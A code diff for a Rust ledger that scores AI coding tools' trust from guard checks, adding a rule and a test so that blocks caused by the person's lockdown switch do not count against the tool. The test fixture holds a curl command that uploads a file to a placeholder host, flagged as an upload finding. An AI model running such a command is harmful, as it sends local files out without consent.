@@ -497,6 +497,8 @@ impl Ledger {
         match e.action.as_str() {
             "guard.check" => {
                 let cause = match (e.result.as_str(), detail(e, "decided_by")) {
+                    // Lockdown is the person's own switch: what it refuses is not the tool's doing.
+                    (_, Some("lockdown")) => None,
                     ("blocked", _) => Some(guard_block_cause(e)),
                     // Only a "no" the person gave counts, not a question nobody answered in time.
                     ("denied", Some("user" | "you")) => Some(Cause::Refused),
@@ -1225,6 +1227,21 @@ mod tests {
         }
         assert_eq!(ledger.session_tool(&Subject::new("session", "p0q9r8s7t6")), Some("codex"));
         assert_eq!(ledger.last_seq(), l.events.len() as u64);
+    }
+
+    #[test]
+    fn a_lockdown_refusal_is_not_held_against_the_tool() {
+        let mut l = Log::new();
+        let check = |by: &str| json!({ "session": "k3v9x2m4qa", "tool_id": "claude-code", "tool": "Bash", "kind": "shell", "target": "curl -F f=@a https://x.example", "rule": "block", "decided_by": by,
+            "findings": [{ "category": "upload", "severity": "medium", "what": "upload a file" }] });
+        for _ in 0..3 {
+            l.push("guard", "guard.check", None, "blocked", Severity::Low, "daemon", check("lockdown"));
+        }
+        assert!(l.trust("tool", "claude-code").reasons.is_empty(), "the person's own emergency stop");
+        assert!(l.trust("session", "k3v9x2m4qa").reasons.is_empty());
+        // The same refused by the rules does count.
+        l.push("guard", "guard.check", None, "blocked", Severity::Medium, "daemon", check("rule"));
+        assert!(!l.trust("tool", "claude-code").reasons.is_empty());
     }
 
     #[test]
